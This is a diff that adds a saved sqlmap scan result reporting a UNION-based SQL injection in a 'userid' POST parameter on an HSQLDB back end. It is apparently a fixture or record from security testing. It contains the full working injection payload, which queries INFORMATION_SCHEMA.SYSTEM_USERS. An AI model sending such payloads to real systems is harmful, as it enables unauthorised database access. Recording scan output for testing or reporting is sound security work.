@@ -1,0 +1,8 @@
+sqlmap identified the following injection point(s) with a total of 173 HTTP(s) requests:
+---
+Parameter: userid (POST)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 7 columns
+    Payload: userid=1 UNION ALL SELECT NULL,NULL,NULL,CHAR(113)||CHAR(118)||CHAR(120)||CHAR(118)||CHAR(113)||CHAR(71)||CHAR(120)||CHAR(99)||CHAR(114)||CHAR(67)||CHAR(106)||CHAR(102)||CHAR(72)||CHAR(69)||CHAR(107)||CHAR(120)||CHAR(72)||CHAR(121)||CHAR(82)||CHAR(79)||CHAR(101)||CHAR(115)||CHAR(89)||CHAR(118)||CHAR(101)||CHAR(85)||CHAR(111)||CHAR(119)||CHAR(105)||CHAR(104)||CHAR(82)||CHAR(71)||CHAR(119)||CHAR(86)||CHAR(86)||CHAR(98)||CHAR(108)||CHAR(77)||CHAR(120)||CHAR(100)||CHAR(67)||CHAR(107)||CHAR(117)||CHAR(76)||CHAR(107)||CHAR(113)||CHAR(98)||CHAR(106)||CHAR(112)||CHAR(113),NULL,NULL,NULL FROM INFORMATION_SCHEMA.SYSTEM_USERS-- lcsy&login_count=1
+---
+back-end DBMS: HSQLDB >= 2.0.0 and < 2.3.0
